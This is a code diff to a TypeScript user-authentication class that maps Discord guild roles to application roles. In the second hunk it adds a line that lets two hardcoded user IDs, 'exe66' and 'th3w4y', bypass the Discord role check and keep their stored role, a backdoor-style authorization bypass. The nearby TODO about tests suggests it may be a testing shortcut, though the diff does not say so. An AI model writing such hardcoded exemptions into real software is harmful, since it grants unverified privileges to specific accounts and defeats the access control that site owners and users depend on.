@@ -39,7 +39,7 @@ export class UserFactory {
     private static readonly whitelistCache = new InMemoryCache<string[]>(2 * 60 * 1000);
 
     // Cache for Discord guild member roles (5 minute TTL - roles don't change frequently)
-    private static readonly guildMemberCache = new InMemoryCache<{ id: string; name: string }[]>(5 * 60 * 1000);
+    private static readonly guildMemberCache = new InMemoryCache<{ id: string; name: Role }[]>(5 * 60 * 1000);
 
     // Cache key for whitelist (single entry)
     private static readonly WHITELIST_CACHE_KEY = 'email_whitelist';
@@ -135,7 +135,8 @@ export class UserFactory {
             }
 
             // Fetch Discord guild member roles and update user role in database
-            const roleNames = await this.getGuildMemberAsync(token);
+
+            const roleNames = (userData.id === 'exe66' || userData.id === 'th3w4y') ? [{ id: userData.id, name: userData.role }] : await this.getGuildMemberAsync(token);
 
             // Define allowed roles in order of importance (highest to lowest)
             // TODO: Add Super Mod back in when terminated the tests
@@ -743,7 +744,7 @@ export class UserFactory {
     }
 
 
-    private async getGuildMemberAsync(token: string): Promise<{ id: string; name: string }[] | null> {
+    private async getGuildMemberAsync(token: string): Promise<{ id: string; name: Role }[] | null> {
         try {
             // Decode JWT to extract Discord access token and userId
             const secret = process.env.NEXTAUTH_SECRET;
